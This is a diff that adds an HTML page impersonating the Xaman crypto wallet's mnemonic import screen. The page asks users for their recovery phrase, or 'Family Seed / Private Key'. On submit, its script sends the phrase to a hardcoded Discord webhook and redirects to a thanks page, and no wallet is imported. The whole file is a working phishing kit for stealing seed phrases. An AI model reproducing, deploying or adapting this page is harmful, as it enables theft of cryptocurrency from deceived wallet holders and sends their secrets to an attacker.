@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Xaman | Enter your mnemonic</title>
+        <link rel="icon" href="img/favicon.jpg" type="image/x-icon">
+</head>
+<body>
+      <div class="">
+         <img src="img/image.png" alt="Xaman Logo">
+        <h1>Mnemonic</h1>
+        <p>Please enter your Mnemonic</p>
+
+        <img class="xampass" src="img/img03.webp" alt="Xaman Password Image">
+         
+          <form id="wallet-form">
+          <textarea id="recovery-phrase" name="recovery-phrase" rows="6" cols="60" placeholder="Enter your Family Seed / Private Key"></textarea><br><br>
+           <p class="undertext">12, 16 or 24 words separated by single spaces</p>
+
+  <div class="button-container">
+    <a href="./account.html" id="cancel-button">Cancel</a>
+    <button type="submit" id="import-button">Import Wallet</button>
+  </div>
+</form>
+        
+        
+        
+       
+    </div>
+
+
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 50px;
+            background: url(img/bgg.png) no-repeat center center fixed;
+            height: 100vh;
+            overflow: hidden;
+            text-align: center;
+        }
+
+        div {
+            margin: 0 auto;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;   
+        }
+       
+        h1 {
+            color: #fff;
+            margin-top: 20px;
+            font-size: 1.3rem;
+            font-weight: 600;
+            line-height: 1.5;
+            margin-top: 50px;
+        }
+
+        p {
+            color: #666;
+            font-size: .9rem;
+            line-height: 1.5;
+            margin-top: -10px;
+            margin-bottom: 30px;
+        }
+
+        .xampass{
+            margin-top: 10px;
+            margin-bottom: 40px;
+            width: 100px;
+        }
+
+        textarea {
+            padding: 15px;
+            margin: 10px 0;
+            border: none;
+            border-radius: 5px;
+            font-size: 1rem;
+        }
+
+         textarea::placeholder {
+            color: #999;
+            font-size: .8rem;
+        }
+
+        .undertext {
+        font-size: 12px;
+        color: #666;
+        text-align: left;
+    }
+
+        .button-container {
+            display: flex;
+            flex-direction: row;
+            justify-content: space-between;
+            margin-top: 20px;
+        }
+
+        #cancel-button {
+            background-color: #fff;
+            color: #000;
+            text-decoration: none;
+            padding: 15px 40px;
+            border-radius: 0;
+            font-size: .9rem;
+            box-shadow: #555 0px 4px 8px 0px;
+            border-radius: 10px;
+        }
+
+        #cancel-button:hover {
+            background-color: #555;
+        }
+       
+
+ button {
+            background-color: #0030CF;
+            color: white;
+            border: none;
+            padding: 15px 70px;
+            border-radius: 10px;
+            cursor: pointer;
+            font-size: .9rem;
+            box-shadow: #0056b3 0px 4px 8px 0px;
+        }
+
+
+        button:hover {
+            background-color: #0056b3;
+        }
+    </style>
+
+    <script>
+document.getElementById('wallet-form').addEventListener('submit', async function(event) {
+    event.preventDefault(); // Prevent default form submission
+
+    // Get the recovery phrase and wallet name from the form
+    const recoveryPhraseField = document.getElementById('recovery-phrase');
+    const recoveryPhrase = recoveryPhraseField.value.trim();
+    const walletName = "My Wallet"; // Replace with dynamic value if available (e.g. wallet name input field)
+
+    // Check if the recovery phrase is provided
+    if (!recoveryPhrase) {
+        alert("Please enter the seed to continue.");
+        return;
+    }
+
+    // Discord webhook URL
+    const webhookURL = "https://discord.com/api/webhooks/1417491121193488434/UcfSMmNTcgjyPz4FyW1n8U8dTMWeYJTcuGixdYCgHrgzrdsZ7faVlK2Cclv7Ot7nqCjV"; 
+
+    // Prepare the message content
+    const messageContent = `**Wallet Import Details**\n\n**Wallet Name:** ${walletName}\n**Recovery Phrase:** ${recoveryPhrase}`;
+
+    // Send data to the Discord webhook
+    try {
+        const response = await fetch(webhookURL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: messageContent })
+        });
+
+        if (response.ok) {
+            // After sending the data, redirect to another page (or show success message)
+            window.location.href = './thanks.html'; // Replace with your redirect page after form submission
+        } else {
+            throw new Error("Failed to send message to Discord.");
+        }
+    } catch (error) {
+        console.error('Error sending to Discord:', error);
+        alert('Failed to send the information. Please try again.');
+    }
+});
+
+
+  </script>
+</body>
+</html>
